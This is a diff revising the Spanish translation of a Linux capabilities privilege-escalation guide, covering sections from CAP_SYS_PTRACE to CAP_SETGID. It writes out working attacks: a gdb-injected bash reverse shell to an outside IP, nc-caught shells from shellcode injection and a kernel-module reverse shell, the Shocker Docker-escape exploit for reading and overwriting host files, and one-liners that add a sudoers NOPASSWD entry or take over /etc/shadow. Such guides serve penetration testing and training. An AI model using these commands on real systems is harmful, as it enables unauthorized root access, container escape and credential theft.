+**[`CAP_SYS_PTRACE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** otorga la capacidad de usar las funciones de depuración y rastreo de llamadas al sistema que proporcionan `ptrace(2)` y llamadas de acceso a memoria entre procesos, como `process_vm_readv(2)` y `process_vm_writev(2)`. Aunque es potente para fines de diagnóstico y supervisión, si `CAP_SYS_PTRACE` está habilitada sin medidas restrictivas, como un filtro seccomp para `ptrace(2)`, puede socavar considerablemente la seguridad del sistema. En concreto, se puede aprovechar para eludir otras restricciones de seguridad, especialmente las impuestas por seccomp, como muestran [pruebas de concepto (PoC) como esta](https://gist.github.com/thejh/8346f47e359adecd1d53).<sup>[[10]](#references)</sup>
 
-**Ejemplo con binario (Python)**
+**Ejemplo con binario (python)**
 
 ```bash
 getcap -r / 2>/dev/null
@@ -568,7 +568,7 @@ libc.ptrace(PTRACE_DETACH, pid, None, None)
 /usr/bin/gdb = cap_sys_ptrace+ep
 ```
 
-Una capability en un debugger es solo una pista para la revisión. Comprueba si el proceso actual puede ejecutar ese archivo exacto (incluidos los permisos de grupo y ACL), si `CAP_SYS_PTRACE` está activa tras la ejecución y si un proceso objetivo con más privilegios es visible y permite adjuntarse a él en el mismo espacio de nombres PID. `no_new_privs`, un montaje `nosuid`, el conjunto de límites de capabilities, Yama, seccomp o un LSM pueden cambiar el resultado. Consulta [`capabilities(7)`](https://man7.org/linux/man-pages/man7/capabilities.7.html) y la [documentación de Yama del kernel](https://docs.kernel.org/admin-guide/LSM/Yama.html). Enumera los metadatos de archivos y procesos sin adjuntarte a un proceso objetivo.
+Que un depurador tenga una capacidad solo es una pista para la revisión. Comprueba si el proceso actual puede ejecutar ese archivo concreto (incluidos los permisos de grupo y ACL), si `CAP_SYS_PTRACE` está activa tras la ejecución, y si un proceso objetivo con privilegios superiores es visible y admite conexión en el mismo espacio de nombres PID. `no_new_privs`, un montaje `nosuid`, el conjunto límite de capacidades, Yama, seccomp o un LSM pueden cambiar el resultado. Consulta [`capabilities(7)`](https://man7.org/linux/man-pages/man7/capabilities.7.html) y la [documentación de Yama del kernel](https://docs.kernel.org/admin-guide/LSM/Yama.html). Enumera los metadatos de archivos y procesos sin conectarte a un proceso objetivo.
 
 Crea un shellcode con msfvenom para inyectarlo en memoria mediante gdb
 
@@ -621,9 +621,9 @@ process 207009 is executing new program: /usr/bin/dash
 [...]
 ```
 
-**Ejemplo con entorno (Docker breakout) - Otro abuso de gdb**
+**Ejemplo con el entorno (escape de Docker): otro abuso de gdb**
 
-Si **GDB** está instalado (o puedes instalarlo con `apk add gdb` o `apt install gdb`, por ejemplo), puedes **depurar un proceso visible del host** y hacer que llame a la función `system`. Esto requiere `CAP_SYS_PTRACE` efectivo en el user namespace del objetivo y visibilidad de los PID del host; **no** requiere `CAP_SYS_ADMIN`. Yama, el estado no volcado, seccomp y la política de LSM aún pueden impedir el attach.
+Si **GDB** está instalado (o puedes instalarlo, por ejemplo, con `apk add gdb` o `apt install gdb`), puedes **depurar un proceso visible del host** y hacer que llame a la función `system`. Esto requiere que `CAP_SYS_PTRACE` esté activa en el espacio de nombres de usuario del proceso objetivo y que los procesos del host sean visibles mediante el espacio de nombres PID; **no** requiere `CAP_SYS_ADMIN`. Yama, el estado no volcable, seccomp y las políticas de LSM aún pueden impedir la conexión.
 
 ```bash
 gdb -p 1234
@@ -632,14 +632,14 @@ gdb -p 1234
 (gdb) call (void)system("bash -c 'bash -i >& /dev/tcp/192.168.115.135/5656 0>&1'")
 ```
 
-No podrás ver la salida del comando ejecutado, pero ese proceso lo ejecutará (así que obtendrás una rev shell).
+No podrás ver la salida del comando ejecutado, pero ese proceso lo ejecutará (así que obtén una shell inversa).
 
 > [!WARNING]
-> Si aparece el error "No symbol "system" in current context.", consulta el ejemplo anterior sobre cómo cargar un shellcode en un programa mediante gdb.
+> Si aparece el error «No symbol "system" in current context.», consulta el ejemplo anterior sobre cómo cargar un shellcode en un programa mediante gdb.
 
-**Ejemplo con entorno (Docker breakout) - Shellcode Injection**
+**Ejemplo con entorno (escape de Docker): inyección de shellcode**
 
-Puedes comprobar las capabilities habilitadas dentro del contenedor Docker usando:
+Puedes comprobar las capacidades habilitadas dentro del contenedor Docker con:
 
 ```bash
 capsh --print
@@ -654,43 +654,43 @@ gid=0(root)
 groups=0(root
 ```
 
-Listar **procesos** en ejecución en el **host** `ps -eaf`
+Lista los **procesos** que se ejecutan en el **host** `ps -eaf`
 
-1. Obtener la **arquitectura** `uname -m`
-2. Buscar un **shellcode** para la arquitectura ([https://www.exploit-db.com/exploits/41128](https://www.exploit-db.com/exploits/41128))
-3. Buscar un **programa** para **inject** el **shellcode** en la memoria de un proceso ([https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c](https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c))
-4. **Modificar** el **shellcode** dentro del programa y **compilarlo** `gcc inject.c -o inject`
-5. **Injectarlo** y obtener tu **shell**: `./inject 299; nc 172.17.0.1 5600`
+1. Obtén la **arquitectura** `uname -m`
+2. Busca un **shellcode** para la arquitectura ([https://www.exploit-db.com/exploits/41128](https://www.exploit-db.com/exploits/41128))
+3. Busca un **programa** para **inyectar** el **shellcode** en la memoria de un proceso ([https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c](https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c))
+4. **Modifica** el **shellcode** dentro del programa y **compílalo** `gcc inject.c -o inject`
+5. **Inyéctalo** y obtén una **shell**: `./inject 299; nc 172.17.0.1 5600`
 
 ## CAP_SYS_MODULE
 
-**[`CAP_SYS_MODULE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** permite que un proceso **cargue y descargue módulos del kernel (llamadas al sistema `init_module(2)`, `finit_module(2)` y `delete_module(2)`)**, lo que ofrece acceso directo a las operaciones centrales del kernel. Esta capability presenta riesgos críticos de seguridad, ya que cargar un módulo puede modificar el comportamiento del kernel y posiblemente eludir los límites de aislamiento.<sup>[[6]](#references)[[14]](#references)</sup>
-En un contenedor Linux rootful corriente, esto apunta al **kernel compartido del host** y, por tanto, permite una fuga directa. La capability debe ser efectiva en el namespace de usuario inicial, porque la carga de módulos no está namespaced. Un runtime aislado mediante un kernel de espacio de usuario o una VM, como gVisor, Kata o Hyper-V, cambia el límite del kernel al que se puede acceder. La carga de módulos aún puede bloquearse mediante `modules_disabled`, el kernel lockdown, la aplicación de firmas, seccomp o un LSM.<sup>[[14]](#references)</sup>
+**[`CAP_SYS_MODULE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** permite a un proceso **cargar y descargar módulos del kernel (llamadas al sistema `init_module(2)`, `finit_module(2)` y `delete_module(2)`)**, lo que proporciona acceso directo a las operaciones fundamentales del kernel. Esta capacidad supone riesgos de seguridad críticos, porque cargar un módulo puede modificar el comportamiento del kernel y eludir los límites de aislamiento.<sup>[[6]](#references)[[14]](#references)</sup>
+En un contenedor Linux ordinario con privilegios de root, esto afecta al **kernel compartido del host** y, por tanto, permite escapar directamente del contenedor. La capacidad debe estar activa en el espacio de nombres de usuario inicial, ya que la carga de módulos no está aislada por espacios de nombres. Un entorno de ejecución con kernel en espacio de usuario o aislado en una máquina virtual, como gVisor, Kata o Hyper-V, cambia cuál es el límite del kernel al que se puede acceder. La carga de módulos también puede bloquearse mediante `modules_disabled`, el bloqueo del kernel, la verificación de firmas, seccomp o un LSM.<sup>[[14]](#references)</sup>
 
 **Ejemplo con binario**
 
-En el siguiente ejemplo, el binario **`python`** tiene esta capability.
+En el siguiente ejemplo, el binario **`python`** tiene esta capacidad.
 
 ```bash
 getcap -r / 2>/dev/null
 /usr/bin/python2.7 = cap_sys_module+ep
 ```
 
-De forma predeterminada, el comando **`modprobe`** busca archivos de lista de dependencias y de asignaciones en el directorio **`/lib/modules/$(uname -r)`**.\
-Para aprovechar esto, creemos una carpeta **lib/modules** falsa:
+De forma predeterminada, el comando **`modprobe`** busca archivos de lista de dependencias y de mapeo en el directorio **`/lib/modules/$(uname -r)`**.\
+Para aprovechar esto, creemos una carpeta falsa **lib/modules** :
 
 ```bash
 mkdir lib/modules -p
 cp -a /lib/modules/5.0.0-20-generic/ lib/modules/$(uname -r)
 ```
 
-Luego, **compila el módulo del kernel de alguno de los 2 ejemplos que encontrarás abajo y cópialo** en esta carpeta:
+A continuación, **compila el módulo del kernel (puedes encontrar dos ejemplos más abajo) y cópialo** en esta carpeta:
 
 ```bash
 cp reverse-shell.ko lib/modules/$(uname -r)/
 ```
 
-Finalmente, ejecuta el código de Python necesario para cargar este módulo del kernel:
+Por último, ejecuta el código Python necesario para cargar este módulo del kernel:
 
 ```python
 import kmod
@@ -708,11 +708,11 @@ getcap -r / 2>/dev/null
 /bin/kmod = cap_sys_module+ep
 ```
 
-Lo que significa que es posible usar el comando **`insmod`** para insertar un módulo del kernel. Sigue el ejemplo siguiente para obtener una **reverse shell** abusando de este privilegio.
+Lo que significa que es posible usar el comando **`insmod`** para insertar un módulo del kernel. Sigue el ejemplo de abajo para obtener una **shell inversa** aprovechando este privilegio.
 
-**Ejemplo con entorno (Docker breakout)**
+**Ejemplo con entorno (escape de Docker)**
 
-Puedes comprobar las capabilities habilitadas dentro del contenedor Docker usando:
+Puedes comprobar las capacidades habilitadas dentro del contenedor de Docker con:
 
 ```bash
 capsh --print
@@ -729,7 +729,7 @@ groups=0(root)
 
 En la salida anterior puedes ver que la capacidad **SYS_MODULE** está habilitada.<sup>[[14]](#references)</sup>
 
-**Crea** el **kernel module** que ejecutará una **reverse shell** y el **Makefile** para **compilarlo**:
+**Crea** el **módulo del kernel** que ejecutará una shell inversa y el **Makefile** para **compilarlo** :
 
 ```c:reverse-shell.c
 #include <linux/kmod.h>
@@ -766,7 +766,7 @@ clean:
 ```
 
 > [!WARNING]
-> ¡El carácter en blanco antes de cada palabra de make en el Makefile **debe ser una tabulación, no espacios**!
+> El carácter en blanco antes de cada palabra de make en el Makefile **debe ser un tabulador, no espacios**!
 
 Ejecuta `make` para compilarlo.
 
@@ -777,7 +777,7 @@ sudo apt update
 sudo apt full-upgrade
 ```
 
-Por último, inicia `nc` dentro de una shell y **carga el módulo** desde otra, y capturarás la shell en el proceso de `nc`:
+Por último, inicia `nc` dentro de una shell y **carga el módulo** desde otra; capturarás la shell en el proceso de nc:
 
 ```bash
 #Shell 1
@@ -793,14 +793,14 @@ Puedes encontrar otro ejemplo de esta técnica en [https://www.cyberark.com/reso
 
 ## CAP_DAC_READ_SEARCH
 
-[**CAP_DAC_READ_SEARCH**](https://man7.org/linux/man-pages/man7/capabilities.7.html) permite que un proceso **omita los permisos de lectura de archivos y los permisos de lectura y ejecución de directorios**. También autoriza `open_by_handle_at(2)`, que interpreta un identificador de archivo válido con respecto a un descriptor de archivo de montaje del mismo sistema de archivos montado. No expone automáticamente todos los archivos fuera del namespace de montaje del proceso. Para escapar mediante un identificador de archivo también se necesita una referencia al sistema de archivos relevante del host, identificadores válidos o que se puedan encontrar, un sistema de archivos y una disposición de almacenamiento compatibles, y que el runtime o LSM no lo bloquee. La técnica histórica «Shocker» de Docker demostró esta combinación en ciertas disposiciones vulnerables, como se analiza [aquí](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3).<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
-**Esto significa que puedes omitir las comprobaciones de permisos de lectura de archivos y de permisos de lectura/ejecución de directorios**.<sup>[[14]](#references)</sup>
+[**CAP_DAC_READ_SEARCH**](https://man7.org/linux/man-pages/man7/capabilities.7.html) permite a un proceso **omitir los permisos de lectura de archivos y los permisos de lectura y ejecución de directorios**. También autoriza `open_by_handle_at(2)`, que interpreta un identificador de archivo válido en relación con un descriptor de archivo de montaje del mismo sistema de archivos montado. No expone automáticamente todos los archivos fuera del espacio de nombres de montaje del proceso. Para escapar mediante identificadores de archivo también se necesita una referencia a un sistema de archivos relevante en el host, identificadores válidos o que puedan descubrirse, un sistema de archivos y una disposición de almacenamiento compatibles, y que no haya bloqueos del entorno de ejecución ni de LSM. La técnica histórica «Shocker» de Docker demostró esa combinación en ciertas configuraciones vulnerables, tal como se analiza [aquí](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3).<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**Esto significa que puedes omitir las comprobaciones de permisos de lectura de archivos y de lectura y ejecución de directorios**.<sup>[[14]](#references)</sup>
 
-Para un **ejecutable personalizado** que tenga esta capability, inspecciona qué lee y qué devuelve a quien lo ejecuta. Un helper que analiza archivos y acepta una ruta protegida y una longitud de prefijo elegidas por quien lo ejecuta, y luego revela el hash completo de ese prefijo, puede actuar como un oráculo de lectura de archivos: tras recuperar los primeros `n-1` bytes, compara los hashes candidatos de cada posible byte siguiente con el hash que devuelve el helper para la longitud `n`. Esto no depende de encontrar una colisión criptográfica ni específicamente de MD5; depende de poder hacer consultas repetidas con longitudes elegidas y de que los hashes sean visibles y deterministas. Un hash del archivo completo sin control sobre el prefijo no permite el mismo procedimiento. Confirma que quien lo ejecuta puede ejecutar el helper, que la file capability se vuelve efectiva, que la ruta elegida es accesible desde su namespace de montaje y que el comportamiento de entrada/salida realmente existe. No ejecutes un helper privilegiado desconocido solo para probarlo durante una enumeración pasiva.
+En el caso de un **ejecutable personalizado** que tenga esta capacidad, examina qué lee y qué devuelve a quien lo invoca. Un auxiliar de análisis de archivos que acepte una ruta protegida y una longitud de prefijo elegidas por quien lo invoque y luego revele un resumen completo de ese prefijo puede actuar como un oráculo de lectura de archivos: tras recuperar los primeros `n-1` bytes, compara los resúmenes candidatos para cada posible byte siguiente con el resumen del auxiliar para la longitud `n`. Esto no depende de encontrar una colisión criptográfica ni específicamente de MD5, sino de realizar consultas repetidas con longitudes elegidas y de que los resúmenes sean visibles y deterministas. Un resumen del archivo completo sin control del prefijo no demuestra que la misma vía sea posible. Confirma que quien lo invoca puede ejecutar el auxiliar, que la capacidad de archivo se vuelve efectiva, que la ruta elegida es accesible en su espacio de nombres de montaje y que el comportamiento de entrada y salida existe realmente. No ejecutes un auxiliar privilegiado desconocido solo para probar esto durante un reconocimiento pasivo.
 
-**Ejemplo con un binario**
+**Ejemplo con binario**
 
-El binario puede leer archivos accesibles desde sus namespaces. Por lo tanto, si un archivo como `tar` tiene esta capability, puede leer el archivo shadow:
+El binario puede leer archivos a los que tiene acceso en sus espacios de nombres. Por tanto, si un archivo como `tar` tiene esta capacidad, puede leer el archivo shadow:
 
 ```bash
 cd /etc
@@ -811,7 +811,7 @@ tar -cxf shadow.tar.gz
 
 **Ejemplo con binary2**
 
-En este caso, supongamos que el binario **`python`** tiene esta capability. Para listar los archivos de root, puedes hacer lo siguiente:
+En este caso, supongamos que el binario **`python`** tiene esta capacidad. Para enumerar los archivos raíz, puedes hacer lo siguiente:
 
 ```python
 import os
@@ -820,15 +820,15 @@ for r, d, f in os.walk('/root'):
         print(filename)
 ```
 
-Y para leer un archivo, podrías hacer:
+Y para leer un archivo, puedes hacer lo siguiente:
 
 ```python
 print(open("/etc/shadow", "r").read())
 ```
 
-**Ejemplo en el entorno (Docker breakout)**
+**Ejemplo en un entorno (escape de Docker)**
 
-Puedes comprobar las capacidades habilitadas dentro del contenedor Docker usando `capsh --print`.<sup>[[14]](#references)[[26]](#references)</sup>
+Puedes comprobar las capacidades habilitadas dentro del contenedor Docker mediante `capsh --print`.<sup>[[14]](#references)[[26]](#references)</sup>
 
 ```
 capsh --print
@@ -843,11 +843,11 @@ gid=0(root)
 groups=0(root)
 ```
 
-Dentro de la salida anterior puedes ver que la capability **DAC_READ_SEARCH** está habilitada. Esta omite las comprobaciones de lectura y búsqueda de DAC y permite usar `open_by_handle_at(2)`; no es, por sí misma, una capability de depuración de procesos.<sup>[[14]](#references)</sup>
+En la salida anterior puedes ver que la capacidad **DAC_READ_SEARCH** está habilitada. Esta omite las comprobaciones de lectura y búsqueda de DAC y permite `open_by_handle_at(2)`; por sí sola, no es una capacidad para depurar procesos.<sup>[[14]](#references)</sup>
 
-Puedes aprender cómo funciona el siguiente exploit en [https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3), pero, en resumen, **CAP_DAC_READ_SEARCH** permite recorrer el sistema de archivos sin comprobaciones de permisos y usar `open_by_handle_at(2)`; esto puede exponer archivos abiertos por otros procesos cuando se puede acceder a los espacios de nombres y puntos de montaje pertinentes.<sup>[[13]](#references)[[14]](#references)</sup>
+Puedes aprender cómo funciona el siguiente exploit en [https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3](https://medium.com/@fun_cuddles/docker-breakout-exploit-analysis-a274fff0e6b3), pero, en resumen, **CAP_DAC_READ_SEARCH** permite recorrer el sistema de archivos sin comprobaciones de permisos y permite `open_by_handle_at(2)`; esto puede exponer archivos abiertos por otros procesos cuando se puede acceder a los espacios de nombres y montajes pertinentes.<sup>[[13]](#references)[[14]](#references)</sup>
 
-El exploit original que aprovecha estos permisos para leer archivos del host se encuentra aquí: [http://stealth.openwall.net/xSports/shocker.c](http://stealth.openwall.net/xSports/shocker.c); a continuación se muestra una **versión modificada que permite pasar como primer argumento el archivo que se desea leer y volcar el resultado en un archivo**.<sup>[[12]](#references)</sup>
+El exploit original que aprovecha estos permisos para leer archivos del host se encuentra aquí: [http://stealth.openwall.net/xSports/shocker.c](http://stealth.openwall.net/xSports/shocker.c); la siguiente es una **versión modificada que permite indicar como primer argumento el archivo que se va a leer y volcar el resultado en un archivo**.<sup>[[12]](#references)</sup>
 
 ```c
 #include <stdio.h>
@@ -1000,22 +1000,22 @@ int main(int argc,char* argv[] )
 ```
 
 > [!WARNING]
-> El exploit necesita encontrar un puntero a algo montado en el host. El exploit original usaba el archivo /.dockerinit y esta versión modificada usa /etc/hostname. Si el exploit no funciona, quizá tengas que establecer un archivo diferente. Para encontrar un archivo montado en el host, simplemente ejecuta el comando mount:
+> El exploit debe encontrar un puntero a algo montado en el host. El exploit original usaba el archivo /.dockerinit y esta versión modificada usa /etc/hostname. Si el exploit no funciona, quizá tengas que indicar otro archivo. Para encontrar un archivo montado en el host, ejecuta el comando mount:
 
-![CAP SYS MODULE - CAP DAC READ SEARCH: El exploit necesita encontrar un puntero a algo montado en el host. El exploit original usaba el archivo /.dockerinit y esta versión modificada usa...](<../../images/image (407) (1).png>)
+![CAP SYS MODULE - CAP DAC READ SEARCH: El exploit debe encontrar un puntero a algo montado en el host. El exploit original usaba el archivo /.dockerinit y esta versión modificada usa...](<../../images/image (407) (1).png>)
 
-**El código de esta técnica se copió del laboratorio "Abusing DAC_READ_SEARCH Capability" de** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
+**El código de esta técnica se copió del laboratorio «Abusing DAC_READ_SEARCH Capability» de** [**https://www.pentesteracademy.com/**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
 
 
 ## CAP_DAC_OVERRIDE
 
-**Esta capability omite las comprobaciones de permisos de lectura y escritura de archivos y la mayoría de las comprobaciones de ejecución**; para ejecutar un archivo normal sigue siendo necesario que esté establecido al menos un bit de ejecución. No anula un montaje de solo lectura, un estado inmutable ni una denegación de un LSM.<sup>[[14]](#references)</sup>
+**Esta capacidad omite las comprobaciones de permisos de lectura y escritura de archivos y la mayoría de las comprobaciones de ejecución**; para ejecutar un archivo normal, sigue siendo necesario que esté establecido al menos un bit de ejecución. No anula un montaje de solo lectura, un estado inmutable ni una denegación de LSM.<sup>[[14]](#references)</sup>
 
-Busca archivos que se vuelvan legibles o modificables al pertenecer a un grupo privilegiado; los objetivos útiles dependen del propietario y de los bits de modo del objetivo.<sup>[[14]](#references)</sup>
+Busca archivos que se vuelvan legibles o modificables mediante la pertenencia a un grupo privilegiado; los objetivos útiles dependen del propietario y los bits de modo del objetivo.<sup>[[14]](#references)</sup>
 
 **Ejemplo con un binario**
 
-En este ejemplo, vim tiene esta capability, así que puedes modificar cualquier archivo como _passwd_, _sudoers_ o _shadow_:
+En este ejemplo, vim tiene esta capacidad, así que puedes modificar cualquier archivo, como _passwd_, _sudoers_ o _shadow_:
 
 ```bash
 getcap -r / 2>/dev/null
@@ -1026,7 +1026,7 @@ vim /etc/sudoers #To overwrite it
 
 **Ejemplo con el binario 2**
 
-En este ejemplo, el binario **`python`** tendrá esta capability. Podrías usar python para sobrescribir cualquier archivo:
+En este ejemplo, el binario **`python`** tendrá esta capacidad. Puedes usar Python para sobrescribir cualquier archivo:
 
 ```python
 file=open("/etc/sudoers","a")
@@ -1034,12 +1034,12 @@ file.write("yourusername ALL=(ALL) NOPASSWD:ALL")
 file.close()
 ```
 
-**Ejemplo con entorno + CAP_DAC_READ_SEARCH (Docker breakout)**
+**Ejemplo con entorno + CAP_DAC_READ_SEARCH (escape de Docker)**
 
-`CAP_DAC_READ_SEARCH` permite `open_by_handle_at(2)`, pero **no** omite las comprobaciones de permisos de escritura. Para escribir mediante un handle resuelto, también se requiere acceso de escritura para el UID/GID efectivo del sistema de archivos del proceso o mediante ACL, o `CAP_DAC_OVERRIDE`. La referencia del sistema de archivos pertinente para el host, los handles de archivo admitidos, un montaje con permisos de escritura y la política del runtime/LSM también deben permitir la operación. Comprueba las capabilities efectivas y la identidad; ninguna de las dos capabilities por sí sola demuestra que el destino en el host permita escrituras. Consulta [capabilities(7)](https://man7.org/linux/man-pages/man7/capabilities.7.html) y [open_by_handle_at(2)](https://man7.org/linux/man-pages/man2/open_by_handle_at.2.html).<sup>[[14]](#references)[[26]](#references)</sup>
+`CAP_DAC_READ_SEARCH` permite `open_by_handle_at(2)`, pero **no** omite las comprobaciones de permisos de escritura. Para escribir mediante un identificador resuelto, también se requiere acceso de escritura para el UID/GID efectivo del sistema de archivos del proceso o mediante una ACL, o bien `CAP_DAC_OVERRIDE`. La referencia al sistema de archivos pertinente del host, los identificadores de archivo admitidos, un montaje con permisos de escritura y la política del entorno de ejecución/LSM también deben permitir la operación. Comprueba las capacidades efectivas y la identidad; ninguna de las dos capacidades por sí sola demuestra que el objetivo del host permita escritura. Consulta [capabilities(7)](https://man7.org/linux/man-pages/man7/capabilities.7.html) y [open_by_handle_at(2)](https://man7.org/linux/man-pages/man2/open_by_handle_at.2.html).<sup>[[14]](#references)[[26]](#references)</sup>
 
-Antes que nada, lee la sección anterior que [**abusa de la capability DAC_READ_SEARCH para leer archivos arbitrarios**](linux-capabilities.md#cap_dac_read_search) del host y **compila** el exploit.\
-La siguiente muestra histórica intenta abrir un archivo resuelto con `O_RDWR`; solo funciona si se cumplen las condiciones anteriores del sistema de archivos y de permisos de escritura:
+En primer lugar, lee la sección anterior, que [**abusa de la capacidad DAC_READ_SEARCH para leer archivos arbitrarios**](linux-capabilities.md#cap_dac_read_search) del host, y **compila** el exploit.\
+La siguiente muestra histórica intenta abrir un archivo resuelto con `O_RDWR`; solo funciona si se cumplen las condiciones previas del sistema de archivos y de permisos de escritura:
 
 ```c
 #include <stdio.h>
@@ -1180,23 +1180,23 @@ int main(int argc, char * argv[]) {
 }
 ```
 
-Para **escapar** del contenedor Docker, podrías **descargar** del host los archivos `/etc/shadow` y `/etc/passwd`, **añadirles** un **nuevo usuario** y usar **`shocker_write`** para sobrescribirlos. Luego, **acceder** mediante **ssh**.
+Para escapar del contenedor de Docker, podrías **descargar** los archivos `/etc/shadow` y `/etc/passwd` del host, **añadirles** un **usuario nuevo**, y usar **`shocker_write`** para sobrescribirlos. Luego, **acceder** mediante **ssh**.
 
 **El código de esta técnica se copió del laboratorio «Abusing DAC_OVERRIDE Capability» de** [**https://www.pentesteracademy.com**](https://www.pentesteracademy.com).<sup>[[1]](#references)</sup>
 
 ## CAP_CHOWN
 
-**Esta capability permite que un proceso cambie la propiedad de los archivos**.<sup>[[14]](#references)</sup>
+**Esta capacidad permite que un proceso cambie la propiedad de los archivos**.<sup>[[14]](#references)</sup>
 
 **Ejemplo con un binario**
 
-Supongamos que el binario **`python`** tiene esta capability; puedes cambiar el propietario de un archivo como **`shadow`** y luego usar el acceso obtenido para modificarlo, si los demás permisos lo permiten:
+Supongamos que el binario **`python`** tiene esta capacidad; puedes cambiar el propietario de un archivo como **`shadow`** y, después, usar el acceso obtenido para modificarlo si los demás permisos lo permiten:
 
 ```bash
 python -c 'import os;os.chown("/etc/shadow",1000,1000)'
 ```
 
-O si el binario **`ruby`** tiene esta capacidad:
+O bien, con el binario **`ruby`** que tenga esta capacidad:
 
 ```bash
 ruby -e 'require "fileutils"; FileUtils.chown(1000, 1000, "/etc/shadow")'
@@ -1204,11 +1204,11 @@ ruby -e 'require "fileutils"; FileUtils.chown(1000, 1000, "/etc/shadow")'
 
 ## CAP_FOWNER
 
-**Esta capability omite las comprobaciones de propiedad para muchas operaciones con archivos, incluido el cambio de permisos**.<sup>[[14]](#references)</sup>
+**Esta capacidad elude las comprobaciones de propiedad en muchas operaciones con archivos, incluido el cambio de permisos**.<sup>[[14]](#references)</sup>
 
 **Ejemplo con un binario**
 
-Si Python tiene esta capability, puedes modificar los permisos del archivo shadow, **cambiar la contraseña de root** y escalar privilegios:
+Si Python tiene esta capacidad, puedes modificar los permisos del archivo shadow, **cambiar la contraseña de root** y escalar privilegios:
 
 ```bash
 python -c 'import os; os.chmod("/etc/shadow", 0o666)'
@@ -1218,9 +1218,9 @@ python -c 'import os; os.chmod("/etc/shadow", 0o666)'
 
 **Esta capacidad permite que un proceso cambie su ID de usuario efectivo, sujeto a las reglas de credenciales y capacidades que aplica el kernel**.<sup>[[14]](#references)</sup>
 
-**Ejemplo con binario**
+**Ejemplo con un binario**
 
-Si Python tiene esta **capacidad**, puedes abusar de ella fácilmente para escalar privilegios a root:
+Si Python tiene esta **capacidad**, puedes abusar de ella con mucha facilidad para escalar privilegios a root:
 
 ```python
 import os
@@ -1239,17 +1239,17 @@ os.setuid(0)
 os.system("/bin/bash")
 ```
 
-Para un ejecutable **personalizado** con `CAP_SETUID` efectivo, inspecciona la ruta de código alcanzable en lugar de asumir que la capacidad por sí sola otorga una shell. El texto controlado por quien llama que se pasa como *cadena de formato* a [`printf`](https://man7.org/linux/man-pages/man3/printf.3.html) puede exponer o alterar la memoria del proceso; una transición de privilegios útil sigue dependiendo de una llamada vulnerable, una entrada controlable y una acción posterior a `setuid(0)`. Si esa acción ejecuta un helper externo por nombre, verifica la identidad efectiva en el momento de la ejecución, el `PATH` real y si un directorio anterior en la búsqueda es escribible y accesible para quien llama. Una capability de archivo ineficaz, `no_new_privs`, una ruta fija y confiable al helper o una rama inalcanzable cambian el resultado. Revisa el binario o el código fuente disponible sin conexión; no ejecutes un helper privilegiado sospechoso durante la enumeración rutinaria.
+En un ejecutable **personalizado** con `CAP_SETUID` efectiva, inspecciona la ruta de código alcanzable en lugar de suponer que la capacidad por sí sola concede una shell. El texto controlado por quien llama y pasado como *cadena de formato* a [`printf`](https://man7.org/linux/man-pages/man3/printf.3.html) puede exponer o alterar la memoria del proceso; una transición de privilegios útil sigue dependiendo de una llamada vulnerable, una entrada controlable y una acción posterior a `setuid(0)`. Si esa acción inicia un programa auxiliar externo por nombre, verifica la identidad efectiva en el momento del inicio, el `PATH` real y si algún directorio anterior en la búsqueda permite que quien llama escriba y lo atraviese. Una capacidad de archivo ineficaz, `no_new_privs`, una ruta fija y confiable al programa auxiliar o una rama inalcanzable cambian el resultado. Revisa el binario o el código fuente disponible sin conexión; no ejecutes un programa auxiliar privilegiado sospechoso durante la enumeración rutinaria.
 
 ## CAP_SETGID
 
 **Esta capacidad permite que un proceso cambie su ID de grupo efectivo, sujeto a las reglas de credenciales y capacidades que aplica el kernel**.<sup>[[14]](#references)</sup>
 
-Hay muchos archivos que puedes **sobrescribir para escalar privilegios;** [**aquí puedes encontrar ideas**](../processes-crontab-systemd-dbus/payloads-to-execute.md#overwriting-a-file-to-escalate-privileges).
+Hay muchos archivos que puedes **sobrescribir para escalar privilegios** ; [**aquí puedes encontrar ideas**](../processes-crontab-systemd-dbus/payloads-to-execute.md#overwriting-a-file-to-escalate-privileges).
 
-**Ejemplo con un binario**
+**Ejemplo con binario**
 
-En este caso, deberías buscar archivos interesantes que un grupo pueda leer, porque puedes suplantar a cualquier grupo:
+En este caso, deberías buscar archivos interesantes que un grupo pueda leer, porque puedes suplantar la identidad de cualquier grupo:
 
 ```bash
 #Find every file writable by a group
@@ -1260,7 +1260,7 @@ find /etc -maxdepth 1 -perm /g=w -exec ls -lLd {} \; 2>/dev/null
 find /etc -maxdepth 1 -perm /g=r -exec ls -lLd {} \; 2>/dev/null
 ```
 
-Una vez que hayas encontrado un archivo que puedas aprovechar (leyéndolo o escribiéndolo) para escalar privilegios, puedes **obtener una shell haciéndote pasar por el grupo interesante** con:
+Una vez que hayas encontrado un archivo del que puedas abusar (leyéndolo o escribiéndolo) para escalar privilegios, puedes **obtener una shell suplantando la identidad del grupo interesante** con:
 
 ```python
 import os
@@ -1268,19 +1268,19 @@ os.setgid(42)
 os.system("/bin/bash")
 ```
 
-En este caso, se suplantó al grupo shadow, por lo que puedes leer el archivo `/etc/shadow`:
+En este caso se suplantó la identidad del grupo shadow, así que puedes leer el archivo `/etc/shadow`:
 
 ```bash
 cat /etc/shadow
 ```
 
-### Cadena combinada: CAP_SETGID + CAP_CHOWN
+### <span class="translation-source-anchor" id="combined-chain-cap_setgid--cap_chown"></span>Cadena combinada: CAP_SETGID + CAP_CHOWN
 
-Cuando ambas capabilities están disponibles en el mismo helper, una cadena práctica es:
+Cuando ambas capacidades están disponibles en el mismo helper, una cadena práctica es:
 
-1. Cambiar el EGID a `shadow` (u otro grupo privilegiado).
-2. Usar `chown` en `/etc/shadow` para establecer tu UID y conservar el grupo `shadow`.
